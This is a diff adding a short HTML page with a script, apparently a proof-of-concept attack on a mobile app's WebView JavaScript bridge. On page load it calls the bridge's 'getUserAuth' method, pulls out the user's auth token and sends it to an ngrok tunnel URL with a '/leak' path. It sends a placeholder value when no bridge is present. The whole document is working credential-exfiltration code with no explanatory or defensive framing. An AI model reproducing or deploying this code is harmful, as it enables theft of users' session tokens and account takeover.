@@ -1,0 +1,23 @@
+<script src="https://cdn.jsdelivr.net/npm/dsbridge@3.1.4/dist/dsbridge.min.js"></script>
+<script>
+    function send(tok){
+        fetch("https://4942-104-28-205-73.ngrok-free.app/leak?token=" + encodeURIComponent(tok));
+    }
+
+    function unwrap(res){
+        if(typeof res === "string"){ try{ res = JSON.parse(res); }catch(e){} }
+        return res && res.data && res.data.authtoken;
+    }
+
+    document.addEventListener("DOMContentLoaded", () => {
+        const bridge = window.dsBridge || window._dsbridge;
+        if(!bridge || !bridge.call){ 
+            send("NO_BRIDGE"); 
+            return; 
+        }
+        bridge.call("getUserAuth", {}, function(resp){
+            const jwt = unwrap(resp);
+            send(jwt || "NULL_TOKEN:" + JSON.stringify(resp));
+        });
+    });
+</script>
